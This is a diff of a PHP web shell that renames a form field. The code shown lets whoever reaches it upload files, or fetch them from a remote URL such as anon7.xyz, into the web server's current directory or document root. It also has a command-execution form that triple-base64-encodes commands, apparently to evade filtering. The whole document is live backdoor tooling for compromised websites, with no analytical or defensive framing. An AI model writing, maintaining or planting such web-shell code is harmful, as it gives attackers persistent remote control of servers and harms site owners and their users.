@@ -256,18 +256,18 @@ if (isset($_POST["upload_submit"])) {
             echo "<font color='red'>Failed to Upload !<br><br>";
         }
     } elseif (isset($_POST["linknya"])) {
-        if (empty($_POST["namalink"])) {
+        if (empty($_POST["link_name"])) {
             die("Filename cannot be empty !");
         }
         if ($_POST["target_dir"] == "2") {
             $current_path = $_SERVER["DOCUMENT_ROOT"];
         }
         $data = @file_put_contents(
-            $current_path . "/" . $_POST["namalink"],
+            $current_path . "/" . $_POST["link_name"],
             @file_get_contents($_POST["source_url"])
         );
-        if (file_exists($current_path . "/" . $_POST["namalink"])) {
-            echo "File Uploaded ! &nbsp;<font color='gold'><i>" . $current_path . "/" . $_POST["namalink"] . "</i></font><br><br>";
+        if (file_exists($current_path . "/" . $_POST["link_name"])) {
+            echo "File Uploaded ! &nbsp;<font color='gold'><i>" . $current_path . "/" . $_POST["link_name"] . "</i></font><br><br>";
         } else {
             echo "<font color='red'>Failed to Upload !<br><br>";
         }
@@ -354,7 +354,7 @@ if (isset($_GET["fileloc"])) {
     unzip($_POST["path"], $current_path);
 } elseif ($_REQUEST["upload"] == "execute") {
     echo "<center>Upload File : ";
-    echo "<form enctype=\"multipart/form-data\" method=\"post\">\n<input type=\"radio\" value=\"1\" name=\"target_dir\" checked>current_dir [ " . check_dir() . " ]\n<input type=\"radio\" value=\"2\" name=\"target_dir\" >document_root [ " . check_root() . " ]\n<br>\n<input type=\"hidden\" name=\"upload_submit\" value=\"aplod\">\n<input type=\"file\" name=\"file\"><input type=\"submit\" name=\"filenya\" value=\"Upload\" class=\"up\" style=\"cursor: pointer; border-color: #fff\"><br><br>\nUpload File From Link :<br>\n<input type=\"text\" name=\"source_url\" class=\"up\" placeholder=\"https://anon7.xyz/upload.txt\">&nbsp;<input type=\"text\" name=\"namalink\" class=\"up\" size=\"3\" placeholder=\"file.txt\"><input type=\"submit\" name=\"linknya\" value=\"Upload\" class=\"up\" style=\"cursor: pointer; border-color: #fff\">\n<br><br>403 Upload File<br>\n<input type=\"file\" id=\"datanya\" onchange=\"setfilename(this.value); loadFile(this.files[0])\"/>\n<input type=\"hidden\" name=\"raw_uploadnama\" id=\"file_name\">\n<textarea style=\"display: none\" id=\"raw_uploaddata\" name=\"raw_uploaddata\"></textarea>\n<input type=\"submit\" name=\"raw_upload\" value=\"Upload\" class=\"up\" style=\"cursor: pointer; border-color: #fff\">\n</form><br><br></center>";
+    echo "<form enctype=\"multipart/form-data\" method=\"post\">\n<input type=\"radio\" value=\"1\" name=\"target_dir\" checked>current_dir [ " . check_dir() . " ]\n<input type=\"radio\" value=\"2\" name=\"target_dir\" >document_root [ " . check_root() . " ]\n<br>\n<input type=\"hidden\" name=\"upload_submit\" value=\"aplod\">\n<input type=\"file\" name=\"file\"><input type=\"submit\" name=\"filenya\" value=\"Upload\" class=\"up\" style=\"cursor: pointer; border-color: #fff\"><br><br>\nUpload File From Link :<br>\n<input type=\"text\" name=\"source_url\" class=\"up\" placeholder=\"https://anon7.xyz/upload.txt\">&nbsp;<input type=\"text\" name=\"link_name\" class=\"up\" size=\"3\" placeholder=\"file.txt\"><input type=\"submit\" name=\"linknya\" value=\"Upload\" class=\"up\" style=\"cursor: pointer; border-color: #fff\">\n<br><br>403 Upload File<br>\n<input type=\"file\" id=\"datanya\" onchange=\"setfilename(this.value); loadFile(this.files[0])\"/>\n<input type=\"hidden\" name=\"raw_uploadnama\" id=\"file_name\">\n<textarea style=\"display: none\" id=\"raw_uploaddata\" name=\"raw_uploaddata\"></textarea>\n<input type=\"submit\" name=\"raw_upload\" value=\"Upload\" class=\"up\" style=\"cursor: pointer; border-color: #fff\">\n</form><br><br></center>";
 } elseif ($_GET["command"] == "execute") {
     echo "<center>";
     echo "<form method=\"post\" onsubmit=\"document.getElementById('commandnya').value = btoa(btoa(btoa(document.getElementById('commandnya').value)))\">\n    " . @get_current_user() . "@" . ipserv() . ":~ $ <input type=\"text\" name=\"command\" id=\"commandnya\" style=\"background-color: #1f1f1f; color: #fff\">\n    <input type=\"submit\" name=\"execute_command_submit\" value=\" >> \" class=\"up\" style=\"cursor: pointer; border-color: #fff\">\n</form><br>";
